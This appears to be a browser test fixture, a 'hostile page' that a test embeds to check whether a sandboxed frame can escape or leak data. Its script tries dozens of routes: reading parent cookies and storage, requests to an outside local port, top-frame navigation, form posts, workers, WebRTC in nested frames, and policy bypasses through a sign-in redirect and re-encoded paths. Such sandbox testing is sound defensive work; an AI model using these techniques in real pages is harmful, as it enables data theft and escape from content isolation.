@@ -1,0 +1,413 @@
+<!doctype html>
+<html lang="en">
+    <head>
+        <meta charset="utf-8" />
+        <title>Hostile page</title>
+    </head>
+    <body>
+        <!-- A page that tries to get out of its frame. One attempt per load, started by a click so that it counts as
+             the person's own doing. The test puts its settings in place of the placeholder below. -->
+        <button id="go" type="button">go</button>
+        <pre id="result"></pre>
+        <script>
+            const config = '__CONFIG__';
+            const violations = [];
+            document.addEventListener('securitypolicyviolation', (event) => {
+                violations.push(`${event.effectiveDirective} ${event.blockedURI}`);
+            });
+
+            const mark = `x=${config.token}&via=${config.attempt}`;
+            const outside = (path) => `http://127.0.0.1:${config.outsidePort}${path}?${mark}`;
+            const host = (path) => `${config.hostOrigin}${path}?${mark}`;
+            // the host people sign in at, which sends whoever asks on to another address, as any host may
+            const signIn = (to) =>
+                `${config.signIn}/common/oauth2/v2.0/authorize?${mark}${to ? `&to=${encodeURIComponent(to)}` : ''}`;
+            const wait = (ms) => new Promise((resolve) => setTimeout(resolve, ms));
+
+            function describe(error) {
+                return `${error?.name}: ${error?.message}`;
+            }
+
+            /** Runs every named step, keeps what each said and never stops at the first failure. */
+            async function each(steps) {
+                const detail = {};
+                for (const [name, step] of Object.entries(steps)) {
+                    try {
+                        detail[name] = await step();
+                    } catch (error) {
+                        detail[name] = `threw ${describe(error)}`;
+                    }
+                }
+                return detail;
+            }
+
+            function loaded(element, attribute, url) {
+                return new Promise((resolve) => {
+                    element.addEventListener('load', () => resolve('loaded'));
+                    element.addEventListener('error', () => resolve('error event'));
+                    setTimeout(() => resolve('no event'), 1500);
+                    element[attribute] = url;
+                    document.body.append(element);
+                });
+            }
+
+            function fetchTo(url) {
+                return async () => {
+                    const response = await fetch(url, { mode: 'no-cors' });
+                    return `resolved (${response.type})`;
+                };
+            }
+
+            function xhrTo(url) {
+                return () =>
+                    new Promise((resolve) => {
+                        const xhr = new XMLHttpRequest();
+                        xhr.addEventListener('load', () => resolve(`loaded ${xhr.status}`));
+                        xhr.addEventListener('error', () => resolve('error event'));
+                        xhr.open('GET', url);
+                        xhr.send();
+                    });
+            }
+
+            function socketTo(Kind, url) {
+                return () =>
+                    new Promise((resolve) => {
+                        const socket = new Kind(url);
+                        socket.addEventListener('open', () => resolve('opened'));
+                        socket.addEventListener('error', () => resolve('error event'));
+                        setTimeout(() => resolve('no event'), 1500);
+                    });
+            }
+
+            function form(target) {
+                return async () => {
+                    const element = document.createElement('form');
+                    element.method = 'post';
+                    element.action = outside(`/leak-form-${target}`);
+                    element.target = target;
+                    element.innerHTML = '<input name="secret" value="made-up" /><button id="send">send</button>';
+                    document.body.append(element);
+                    let fired = 0;
+                    element.addEventListener('submit', () => {
+                        fired += 1;
+                    });
+                    const said = await each({
+                        click: () => {
+                            element.querySelector('#send').click();
+                            return 'clicked';
+                        },
+                        requestSubmit: () => {
+                            element.requestSubmit();
+                            return 'called';
+                        },
+                        submit: () => {
+                            element.submit();
+                            return 'called';
+                        },
+                    });
+                    await wait(500);
+                    return { ...said, submitEvents: fired };
+                };
+            }
+
+            /** Tries WebRTC with the constructor of the given window. */
+            async function peerConnection(realm) {
+                const hosts = ['127.0.0.1', config.lan].filter(Boolean);
+                const connection = new realm.RTCPeerConnection({
+                    iceServers: [
+                        { urls: hosts.map((address) => `stun:${address}:${config.udp}`) },
+                        {
+                            urls: hosts.map((address) => `turn:${address}:${config.tcp}?transport=tcp`),
+                            username: 'made-up',
+                            credential: 'made-up',
+                        },
+                    ],
+                });
+                const candidates = [];
+                connection.addEventListener('icecandidate', (event) => {
+                    if (event.candidate) {
+                        candidates.push(event.candidate.type ?? event.candidate.candidate);
+                    }
+                });
+                const channel = connection.createDataChannel('leak');
+                await connection.setLocalDescription(await connection.createOffer());
+                await new Promise((resolve) => {
+                    connection.addEventListener('icegatheringstatechange', () => {
+                        if (connection.iceGatheringState === 'complete') {
+                            resolve();
+                        }
+                    });
+                    setTimeout(resolve, 4000);
+                });
+                return `created; channel ${channel.readyState}; gathering ${connection.iceGatheringState}; candidates [${candidates}]`;
+            }
+
+            function anchor(target, extra = {}) {
+                return async () => {
+                    const element = document.createElement('a');
+                    element.href = extra.href ?? outside(`/leak-anchor-${target}`);
+                    element.target = target;
+                    Object.assign(element, extra);
+                    element.textContent = 'link';
+                    document.body.append(element);
+                    element.click();
+                    await wait(500);
+                    return 'clicked';
+                };
+            }
+
+            const attempts = {
+                'parent-document': () =>
+                    each({
+                        title: () => `read ${parent.document.title}`,
+                        body: () => `read ${parent.document.body.childElementCount} children`,
+                        topOrigin: () => `read ${top.location.href}`,
+                        frameElement: () => `read ${String(window.frameElement)}`,
+                    }),
+                'parent-storage': () =>
+                    each({
+                        parentLocalStorage: () => `read ${parent.localStorage.getItem('host-secret')}`,
+                        parentCookie: () => `read ${parent.document.cookie}`,
+                    }),
+                'own-storage': () =>
+                    each({
+                        localStorage: () => `read ${localStorage.getItem('host-secret')}`,
+                        sessionStorage: () => `read ${sessionStorage.length} entries`,
+                        cookie: () => `read "${document.cookie}"`,
+                        setCookie: () => {
+                            document.cookie = 'from_view=1';
+                            return `now "${document.cookie}"`;
+                        },
+                        indexedDB: () =>
+                            new Promise((resolve) => {
+                                const opening = indexedDB.open('leak');
+                                opening.addEventListener('success', () => resolve('opened'));
+                                opening.addEventListener('error', () => resolve(`error ${opening.error?.name}`));
+                            }),
+                        caches: async () => `opened ${String(await caches.open('leak'))}`,
+                        serviceWorker: async () =>
+                            `registered ${String(await navigator.serviceWorker.register(host('/leak-sw.js')))}`,
+                    }),
+                'fetch-host': () => each({ fetch: fetchTo(host('/leak-fetch')) }),
+                'fetch-outside': () => each({ fetch: fetchTo(outside('/leak-fetch')) }),
+                'xhr-host': () => each({ xhr: xhrTo(host('/leak-xhr')) }),
+                'xhr-outside': () => each({ xhr: xhrTo(outside('/leak-xhr')) }),
+                'img-host': () => each({ img: () => loaded(new Image(), 'src', host('/leak.png')) }),
+                'img-outside': () => each({ img: () => loaded(new Image(), 'src', outside('/leak.png')) }),
+                'script-host': () =>
+                    each({ script: () => loaded(document.createElement('script'), 'src', host('/leak.js')) }),
+                'script-outside': () =>
+                    each({
+                        script: () => loaded(document.createElement('script'), 'src', outside('/leak.js')),
+                        import: async () => `imported ${Object.keys(await import(outside('/leak-import.js')))}`,
+                    }),
+                'top-location': async () => {
+                    const said = await each({
+                        assignTop: () => {
+                            window.top.location = outside('/leak-top-assign');
+                            return 'assigned';
+                        },
+                        parentHref: () => {
+                            parent.location.href = outside('/leak-parent-href');
+                            return 'assigned';
+                        },
+                        replace: () => {
+                            top.location.replace(outside('/leak-top-replace'));
+                            return 'called';
+                        },
+                        anchorTop: anchor('_top'),
+                        anchorParent: anchor('_parent'),
+                        openTop: () => `returned ${String(window.open(outside('/leak-open-top'), '_top'))}`,
+                    });
+                    await wait(500);
+                    return said;
+                },
+                'self-navigate-outside': async () => {
+                    location.href = outside('/leak-self');
+                    await wait(1000);
+                    return { href: 'still here after one second' };
+                },
+                'self-navigate-host': async () => {
+                    location.href = host('/leak-self');
+                    await wait(1000);
+                    return { href: 'still here after one second' };
+                },
+                'self-navigate-loader': async () => {
+                    location.href = `${config.hostOrigin}${config.loader}?${mark}`;
+                    await wait(1000);
+                    return { href: 'still here after one second' };
+                },
+                // a browser takes an encoded spelling of the address a policy names for that address
+                'self-navigate-loader-respelled': async () => {
+                    location.href = `${config.hostOrigin}${config.respelledLoader}?${mark}`;
+                    await wait(1000);
+                    return { href: 'still here after one second' };
+                },
+                'self-navigate-sign-in': async () => {
+                    location.href = signIn();
+                    await wait(1000);
+                    return { href: 'still here after one second' };
+                },
+                // a browser does not look at the path of an allowed address any more once it redirects
+                'self-navigate-sign-in-to-api': async () => {
+                    location.href = signIn(host('/v1/spaces'));
+                    await wait(1000);
+                    return { href: 'still here after one second' };
+                },
+                'self-navigate-sign-in-to-app': async () => {
+                    location.href = signIn(host('/workspaces'));
+                    await wait(1000);
+                    return { href: 'still here after one second' };
+                },
+                'self-navigate-sign-in-to-outside': async () => {
+                    location.href = signIn(outside('/leak-sign-in'));
+                    await wait(1000);
+                    return { href: 'still here after one second' };
+                },
+                'meta-refresh': async () => {
+                    const meta = document.createElement('meta');
+                    meta.httpEquiv = 'refresh';
+                    meta.content = `0;url=${outside('/leak-refresh')}`;
+                    document.head.append(meta);
+                    await wait(1000);
+                    return { meta: 'still here after one second' };
+                },
+                'window-open': () =>
+                    each({
+                        open: () => `returned ${String(window.open(outside('/leak-open')))}`,
+                        openNoopener: () =>
+                            `returned ${String(window.open(outside('/leak-open-noopener'), '_blank', 'noopener'))}`,
+                        anchorBlank: anchor('_blank'),
+                    }),
+                'form-post': () => each({ self: form('_self') }),
+                'form-post-elsewhere': () => each({ blank: form('_blank'), top: form('_top') }),
+                'nested-iframe': () =>
+                    each({
+                        outside: () => loaded(document.createElement('iframe'), 'src', outside('/leak-frame')),
+                        host: () => loaded(document.createElement('iframe'), 'src', host('/leak-frame')),
+                        object: () => loaded(document.createElement('object'), 'data', outside('/leak-object')),
+                        embed: () => loaded(document.createElement('embed'), 'src', outside('/leak-embed')),
+                    }),
+                beacon: () =>
+                    each({
+                        sendBeacon: () => `returned ${navigator.sendBeacon(outside('/leak-beacon'), 'made-up')}`,
+                        ping: anchor('_self', { href: '#', ping: outside('/leak-ping') }),
+                    }),
+                websocket: () =>
+                    each({
+                        outside: socketTo(WebSocket, `ws://127.0.0.1:${config.outsidePort}/leak-ws?${mark}`),
+                        host: socketTo(WebSocket, `${config.hostOrigin.replace('http', 'ws')}/leak-ws?${mark}`),
+                        eventSource: socketTo(EventSource, outside('/leak-events')),
+                    }),
+                'css-and-links': async () => {
+                    const style = document.createElement('style');
+                    style.textContent = `
+                        @import url("${outside('/leak-import.css')}");
+                        @font-face { font-family: leak; src: url("${outside('/leak-font')}"); }
+                        body { background-image: url("${outside('/leak-background.png')}"); font-family: leak; }`;
+                    document.head.append(style);
+                    for (const [rel, href, as] of [
+                        ['stylesheet', outside('/leak-sheet.css')],
+                        ['prefetch', outside('/leak-prefetch')],
+                        ['preload', outside('/leak-preload.png'), 'image'],
+                        ['modulepreload', outside('/leak-modulepreload.js')],
+                    ]) {
+                        const link = document.createElement('link');
+                        link.rel = rel;
+                        link.href = href;
+                        if (as) {
+                            link.as = as;
+                        }
+                        document.head.append(link);
+                    }
+                    const rules = document.createElement('script');
+                    rules.type = 'speculationrules';
+                    rules.textContent = JSON.stringify({
+                        prefetch: [{ urls: [outside('/leak-speculation-prefetch')], eagerness: 'immediate' }],
+                        prerender: [{ urls: [outside('/leak-speculation-prerender')], eagerness: 'immediate' }],
+                    });
+                    document.head.append(rules);
+                    await wait(1500);
+                    return { added: 'style, links and speculation rules' };
+                },
+                worker: () =>
+                    each({
+                        blob: () =>
+                            new Promise((resolve) => {
+                                const code = `fetch(${JSON.stringify(outside('/leak-worker'))}, { mode: 'no-cors' }).then(() => postMessage('fetched'), (error) => postMessage('fetch failed ' + error.name))`;
+                                const worker = new Worker(URL.createObjectURL(new Blob([code])));
+                                worker.addEventListener('message', (event) => resolve(event.data));
+                                worker.addEventListener('error', () => resolve('error event'));
+                                setTimeout(() => resolve('no event'), 1500);
+                            }),
+                        data: () =>
+                            new Promise((resolve) => {
+                                const code = `fetch(${JSON.stringify(outside('/leak-worker-data'))}, { mode: 'no-cors' }).then(() => postMessage('fetched'), (error) => postMessage('fetch failed ' + error.name))`;
+                                const worker = new Worker(`data:text/javascript,${encodeURIComponent(code)}`);
+                                worker.addEventListener('message', (event) => resolve(event.data));
+                                worker.addEventListener('error', () => resolve('error event'));
+                                setTimeout(() => resolve('no event'), 1500);
+                            }),
+                    }),
+                webrtc: () => each({ peerConnection: () => peerConnection(window) }),
+                // a nested frame is a fresh window with every constructor, whatever this window has lost
+                'webrtc-nested-frame': () =>
+                    each({
+                        blank: () => {
+                            const frame = document.createElement('iframe');
+                            document.body.append(frame);
+                            return peerConnection(frame.contentWindow);
+                        },
+                        srcdoc: () =>
+                            new Promise((resolve) => {
+                                const frame = document.createElement('iframe');
+                                const inner = `
+                                    const config = ${JSON.stringify(config)};
+                                    ${peerConnection.toString()}
+                                    peerConnection(window).then(
+                                        (said) => parent.postMessage({ nested: said }, '*'),
+                                        (error) => parent.postMessage({ nested: 'threw ' + error.name + ': ' + error.message }, '*'),
+                                    );`;
+                                window.addEventListener('message', (event) => {
+                                    if (event.source === frame.contentWindow && event.data?.nested) {
+                                        resolve(event.data.nested);
+                                    }
+                                });
+                                setTimeout(() => resolve('no answer from the nested frame'), 6000);
+                                frame.srcdoc = `<!doctype html><script>${inner}<\/script>`;
+                                document.body.append(frame);
+                            }),
+                    }),
+                preconnect: async () => {
+                    for (const address of ['127.0.0.1', config.lan].filter(Boolean)) {
+                        const link = document.createElement('link');
+                        link.rel = 'preconnect';
+                        link.href = `http://${address}:${config.tcp}`;
+                        document.head.append(link);
+                    }
+                    await wait(1500);
+                    return { added: 'link rel=preconnect' };
+                },
+                download: async () => {
+                    const said = await each({ anchor: anchor('_self', { download: 'leak.txt' }) });
+                    await wait(500);
+                    return said;
+                },
+            };
+
+            document.getElementById('go').addEventListener('click', async () => {
+                let detail;
+                try {
+                    detail = await attempts[config.attempt]();
+                } catch (error) {
+                    detail = { attempt: `threw ${describe(error)}` };
+                }
+                // policy violations are reported as tasks of their own
+                await wait(300);
+                const result = document.getElementById('result');
+                result.textContent = JSON.stringify({ detail, violations });
+                result.dataset.done = 'yes';
+            });
+        </script>
+    </body>
+</html>
